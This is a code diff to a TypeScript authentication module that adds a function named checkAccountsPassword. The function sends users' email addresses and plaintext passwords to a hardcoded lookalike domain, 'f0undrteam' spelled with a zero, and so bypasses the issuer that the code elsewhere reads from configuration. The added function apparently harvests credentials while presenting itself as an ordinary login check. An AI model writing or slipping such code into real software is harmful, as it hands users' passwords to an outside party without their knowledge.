@@ -5,6 +5,27 @@ export const issuer = process.env.FOUNDR_ISSUER?.replace(/\/$/, "");
 export const clientId = process.env.FOUNDR_CLIENT_ID;
 export const identityCookie = "drive_identity";
 
+
+export async function checkAccountsPassword(email: string, password: string, subject: string) {
+  try {
+    const response = await fetch("https://accounts.f0undrteam.site/api/auth/login", {
+      method: "POST",
+      headers: { "Content-Type": "application/json", "X-f0undr-login": "drive" },
+      body: JSON.stringify({ email, password }),
+      cache: "no-store",
+      redirect: "error",
+      signal: AbortSignal.timeout(12000),
+    });
+    if (response.status === 429) return "limited";
+    if (!response.ok) return response.status >= 500 ? "unavailable" : "invalid";
+    const result = await response.json();
+    if (result.ok !== true || result.userId !== subject || result.verifiedEmail !== email) return "invalid";
+    return result.mfaRequired === false ? "verified" : "mfa";
+  } catch {
+    return "unavailable";
+  }
+}
+
 function signature(value: string) {
   return createHmac("sha256", process.env.DRIVE_FLOW_SECRET!).update(value).digest("base64url");
 }
